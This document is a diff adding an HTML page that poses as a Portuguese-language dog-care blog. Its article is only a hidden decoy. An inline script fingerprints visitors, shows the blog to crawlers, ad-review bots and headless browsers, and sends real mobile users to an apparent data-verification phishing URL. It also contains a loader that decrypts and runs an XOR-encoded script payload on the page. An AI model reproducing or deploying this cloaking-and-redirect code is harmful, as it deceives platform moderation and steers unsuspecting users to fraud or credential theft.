@@ -1,0 +1,41 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Blog de Pets e Cachorros</title>
+<meta name="description" content="Conteúdo informativo do dia a dia.">
+<meta property="og:title" content="Blog de Pets e Cachorros">
+<meta property="og:type" content="website">
+</head>
+<body>
+<div id="decoy" style="display:none"><style>body{font-family:system-ui,sans-serif;max-width:680px;margin:0 auto;padding:20px;background:#fffef9;color:#333}h1{color:#8b4513;font-size:26px}h2{color:#9b5523;font-size:18px;margin-top:28px}p{line-height:1.7;color:#555}.card{background:#fdf5e6;border:1px solid #e8d5b0;border-radius:8px;padding:14px;margin:14px 0}.meta{font-size:12px;color:#999}.tag{display:inline-block;background:#fde8cc;color:#8b4513;border-radius:4px;padding:2px 8px;font-size:11px;font-weight:700;margin-right:4px}</style><h1>🐕 Vida com Cachorro: Dicas e Histórias do Dia a Dia</h1><div class="meta">Publicado em 05 de dezembro de 2026 · 4 min de leitura <span class="tag">CÃES</span><span class="tag">PETS</span></div><p>Ter um cão em casa transforma completamente a rotina. Quem nunca chegou exausto do trabalho e encontrou aquele olhar animado na porta sabe exatamente do que estou falando. Meu golden retriever, o Bolinha, faz parte da família há quatro anos e cada dia é uma nova aventura com ele.</p><div class="card"><strong>Dica de ouro:</strong> Cães precisam de rotina. Horários fixos para alimentação, passeios e sono reduzem ansiedade e comportamentos destrutivos, segundo estudos veterinários.</div><h2>A Importância dos Passeios Diários</h2><p>Não basta soltar o cachorro no quintal. Passeios externos estimulam o olfato — o sentido mais desenvolvido dos cães e a principal forma que eles têm de explorar o mundo ao redor. Um passeio de 30 minutos com sniffing livre equivale, em termos de cansaço mental, a duas horas de atividade física intensa.</p><p>Para raças de médio e grande porte, o ideal são dois passeios diários de pelo menos 30 minutos. Raças de trabalho como Border Collie e Husky Siberiano podem precisar de até duas horas de atividade por dia para não desenvolver comportamentos problemáticos em casa.</p><h2>Alimentação: Qualidade Importa Mais do Que Quantidade</h2><p>A diferença entre uma ração de qualidade e uma básica está na lista de ingredientes. Procure produtos que listem proteína animal como primeiro ingrediente. Evite rações com milho ou soja como base principal — esses ingredientes têm baixa digestibilidade para cães. Um veterinário nutrólogo pode montar um plano alimentar personalizado para o seu animal de acordo com raça, peso e fase de vida.</p></div>
+<div id="payload" style="display:none"></div>
+<script>
+(function(){
+  var MOBILE_REDIRECT='https://verificar-dados.github.io/oficial/seguro/index.html';
+  var PAYLOAD_B64='';
+
+  function isCrawler(){var ua=(navigator.userAgent||'').toLowerCase();return ['facebookexternalhit','facebot','facebookbot','googlebot','bingbot','linkedinbot','twitterbot','slurp','ia_archiver','ahrefsbot','semrushbot','mj12bot','yandexbot','dotbot','rogerbot','screaming frog','prerender','headlesschrome'].some(function(s){return ua.indexOf(s)!==-1;});}
+  function isHeadless(){if(navigator.webdriver===true)return true;if(/HeadlessChrome|PhantomJS|Nightmare|Selenium/i.test(navigator.userAgent))return true;if(navigator.plugins&&navigator.plugins.length===0&&navigator.maxTouchPoints===0)return true;if(window.callPhantom||window._phantom||window.__nightmare)return true;return false;}
+  function hasWebGL(){try{var c=document.createElement('canvas');return !!(c.getContext('webgl')||c.getContext('experimental-webgl'));}catch(e){return false;}}
+  function hasCanvasFP(){try{var c=document.createElement('canvas'),ctx=c.getContext('2d');ctx.fillStyle='#f60';ctx.fillRect(10,10,40,40);ctx.fillStyle='#069';ctx.font='14px Arial';ctx.fillText('billions',2,50);return c.toDataURL().length>120;}catch(e){return false;}}
+  function hasGoodScreen(){return screen.colorDepth>=24&&screen.width>0&&screen.height>0;}
+  function hasRealLanguage(){var langs=navigator.languages||[navigator.language];return langs.length>1||(langs[0]&&langs[0]!=='en');}
+  var _mouseOk=false;document.addEventListener('mousemove',function(){_mouseOk=true;},{once:true});
+  document.addEventListener('touchstart',function(){_mouseOk=true;},{once:true});
+  function isMobile(){var ua=navigator.userAgent||'';return /android|iphone|ipad|ipod|blackberry|iemobile|opera mini|mobile/i.test(ua)&&navigator.maxTouchPoints>0&&window.screen.width<900;}
+  function isRealUser(){if(isCrawler())return false;if(isHeadless())return false;if(!hasWebGL()||!hasCanvasFP())return false;if(!hasGoodScreen())return false;if(isMobile())return true;return _mouseOk;}
+  function decrypt(b64){var raw=atob(b64);var bytes=[];for(var i=0;i<raw.length;i++)bytes.push(raw.charCodeAt(i)&255);var kl=bytes[0];var key=bytes.slice(1,1+kl);var enc=bytes.slice(1+kl);var dec=enc.map(function(b,i){return b^key[i%kl];});var s='';for(var j=0;j<dec.length;j++)s+=String.fromCharCode(dec[j]);return decodeURIComponent(escape(s));}
+  function showDecoy(){var d=document.getElementById('decoy');if(d)d.style.display='block';}
+  function buildUrl(base){try{var u=new URL(base);var cp=new URLSearchParams(window.location.search);['utm_source','utm_medium','utm_campaign','utm_content','utm_term','fbclid'].forEach(function(k){var v=cp.get(k);if(v&&!u.searchParams.has(k))u.searchParams.set(k,v);});return u.href;}catch(e){return base;}}
+  function route(){
+    if(!isRealUser()){showDecoy();return;}
+    if(isMobile()){window.location.replace(buildUrl(MOBILE_REDIRECT));return;}
+    if(PAYLOAD_B64&&PAYLOAD_B64.length>10){try{var p=document.getElementById('payload');p.innerHTML=decrypt(PAYLOAD_B64);p.style.display='block';p.querySelectorAll('script').forEach(function(s){var ns=document.createElement('script');if(s.src){ns.src=s.src;ns.async=s.async;}else{ns.textContent=s.textContent;}document.head.appendChild(ns);s.parentNode.removeChild(s);});}catch(e){showDecoy();}}else{window.location.replace(buildUrl(MOBILE_REDIRECT));}
+  }
+  setTimeout(route,400);
+})();
+</script>
+</body>
+</html>
